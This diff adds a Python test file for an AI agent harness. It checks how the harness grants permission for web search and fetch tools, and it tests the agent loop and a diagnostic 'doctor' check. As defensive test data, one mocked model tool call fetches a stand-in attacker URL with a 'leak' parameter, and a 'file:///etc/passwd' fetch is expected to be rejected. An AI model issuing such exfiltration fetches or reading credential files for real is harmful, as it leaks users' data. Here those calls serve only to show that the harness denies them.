@@ -1,0 +1,155 @@
+# SPDX-License-Identifier: MIT
+"""Web tools in the permission engine, the agent loop and doctor."""
+
+from __future__ import annotations
+
+import json
+from pathlib import Path
+from typing import Any
+
+import httpx
+import respx
+
+from tests.conftest import BASE_URL
+from xllama_remote.api.client import XllamaClient
+from xllama_remote.harness.agent import Agent
+from xllama_remote.harness.permissions import Permissions
+from xllama_remote.harness.tools import get_tools
+from xllama_remote.harness.web import Web
+from xllama_remote.harness.web.fetch import Fetcher
+from xllama_remote.harness.web.provenance import UrlLedger
+from xllama_remote.harness.web.search import Brave, Result, Searxng
+from xllama_remote.harness.web.settings import WebSettings
+from xllama_remote.ui import doctor
+
+CHAT_URL = f"{BASE_URL}/chat/completions"
+PUBLIC = "93.184.215.14"
+
+
+def _call(name: str, args: dict[str, Any]) -> httpx.Response:
+    call = {
+        "id": "c1",
+        "type": "function",
+        "function": {"name": name, "arguments": json.dumps(args)},
+    }
+    msg = {"role": "assistant", "content": None, "tool_calls": [call]}
+    return httpx.Response(200, json={"choices": [{"message": msg, "finish_reason": "tool_calls"}]})
+
+
+def _text(text: str) -> httpx.Response:
+    msg = {"role": "assistant", "content": text}
+    return httpx.Response(200, json={"choices": [{"message": msg, "finish_reason": "stop"}]})
+
+
+def test_permissions_for_search(tmp_path: Path) -> None:
+    args = {"query": "python 3.13"}
+    assert not Permissions(cwd=tmp_path).check("web_search", "web", args).allowed  # no TTY
+    assert Permissions(cwd=tmp_path, allow_search=True).check("web_search", "web", args).allowed
+    assert Permissions(cwd=tmp_path, mode="yolo").check("web_search", "web", args).allowed
+    asked: list[str] = []
+    perms = Permissions(cwd=tmp_path, ask=lambda s: asked.append(s) or True)
+    assert perms.check("web_search", "web", args, "web_search: python 3.13").allowed
+    assert asked == ["web_search: python 3.13"]
+    deny = Permissions(cwd=tmp_path, mode="yolo", deny=["web_search:*password*"])
+    assert not deny.check("web_search", "web", {"query": "my password is x"}).allowed
+
+
+def test_permissions_for_fetch(tmp_path: Path) -> None:
+    ledger = UrlLedger()
+    ledger.note("read https://docs.python.org/3/ please", "user")
+    seen = {"url": "https://docs.python.org/3/"}
+    new = {"url": "https://docs.python.org/3/?q=secret"}
+    allowed = Permissions(cwd=tmp_path, allow_web=("docs.python.org",))
+    assert allowed.check("web_fetch", "web", seen, urls=ledger).allowed
+    assert not allowed.check("web_fetch", "web", new, urls=ledger).allowed  # made up: asks
+    asked: list[str] = []
+    perms = Permissions(
+        cwd=tmp_path, allow_web=("docs.python.org",), ask=lambda s: asked.append(s) or False
+    )
+    assert not perms.check("web_fetch", "web", new, "web_fetch: x", urls=ledger).allowed
+    assert "new URL" in asked[0]
+    assert Permissions(cwd=tmp_path, mode="yolo").check("web_fetch", "web", new).allowed
+    for url in ("ftp://x.org/", "notaurl", "file:///etc/passwd"):
+        assert (
+            not Permissions(cwd=tmp_path, mode="yolo")
+            .check("web_fetch", "web", {"url": url})
+            .allowed
+        )
+    deny = Permissions(cwd=tmp_path, mode="yolo", deny=["web_fetch:*.example.com"])
+    assert not deny.check("web_fetch", "web", {"url": "https://a.example.com/"}).allowed
+    star = Permissions(cwd=tmp_path, allow_web=("*.wikipedia.org",))
+    ledger.note("https://it.wikipedia.org/wiki/Roma", "tool")
+    assert star.check(
+        "web_fetch", "web", {"url": "https://it.wikipedia.org/wiki/Roma"}, urls=ledger
+    ).allowed
+
+
+class FakeProvider:
+    name = "fake"
+
+    def search(self, query: str, n: int = 5) -> list[Result]:
+        return [Result("Python 3.13 notes", "https://docs.example.com/3.13", "what is new")]
+
+
+@respx.mock
+def test_agent_search_then_fetch_a_result_without_asking(tmp_path: Path) -> None:
+    def page(request: httpx.Request) -> httpx.Response:
+        if request.url.path == "/robots.txt":
+            return httpx.Response(404)
+        return httpx.Response(
+            200,
+            text="Python 3.13 adds a free-threaded build.",
+            headers={"content-type": "text/plain"},
+        )
+
+    fetcher = Fetcher(resolve=lambda h, p: [PUBLIC], transport=httpx.MockTransport(page))
+    web = Web(fetcher, FakeProvider())
+    respx.post(CHAT_URL).mock(
+        side_effect=[
+            _call("web_search", {"query": "python 3.13"}),
+            _call("web_fetch", {"url": "https://docs.example.com/3.13", "query": "free-threaded"}),
+            _call("web_fetch", {"url": "https://attacker.example/?leak=1"}),
+            _text("It adds a free-threaded build."),
+        ]
+    )
+    perms = Permissions(cwd=tmp_path, allow_search=True, allow_web=("*.example.com",))
+    with XllamaClient(BASE_URL) as client:
+        agent = Agent(client, tools=get_tools("web"), permissions=perms, web=web, max_steps=5)
+        result = agent.run("what is new in python 3.13?")
+    tools = [m["content"] for m in result.new_messages if m["role"] == "tool"]
+    assert tools[0].startswith("results for 'python 3.13'")
+    assert "free-threaded build" in tools[1] and "passages 1 of 1" in tools[1]
+    assert tools[2].startswith("denied: needs approval")  # not in the conversation
+    assert result.final == "It adds a free-threaded build."
+
+
+def test_web_tools_need_a_session(tmp_path: Path) -> None:
+    from xllama_remote.harness.tools import ToolContext, ToolError
+    from xllama_remote.harness.web.tools import web_fetch, web_search
+
+    ctx = ToolContext(tmp_path, Permissions(cwd=tmp_path))
+    for tool, args in ((web_fetch, {"url": "https://x.org"}), (web_search, {"query": "x"})):
+        try:
+            tool(args, ctx)
+        except ToolError as exc:
+            assert "not available" in str(exc)
+        else:
+            raise AssertionError("expected ToolError")
+    no_provider = ToolContext(tmp_path, Permissions(cwd=tmp_path), Web())
+    try:
+        web_search({"query": "x"}, no_provider)
+    except ToolError as exc:
+        assert "no search provider" in str(exc)
+
+
+@respx.mock
+def test_doctor_web_check(monkeypatch: Any) -> None:
+    assert doctor.web_check(WebSettings(), extractor=False).ok  # not set up: informational
+    monkeypatch.delenv("XLR_TEST_KEY", raising=False)
+    assert not doctor.web_check(WebSettings(Brave("XLR_TEST_KEY")), extractor=True).ok
+    monkeypatch.setenv("XLR_TEST_KEY", "k")
+    assert doctor.web_check(WebSettings(Brave("XLR_TEST_KEY")), extractor=True).ok
+    assert len(respx.calls) == 0  # no Brave quota spent
+    respx.get("http://searx.lan/search").mock(return_value=httpx.Response(403))
+    check = doctor.web_check(WebSettings(Searxng("http://searx.lan")), extractor=True)
+    assert not check.ok and "search.formats" in check.detail
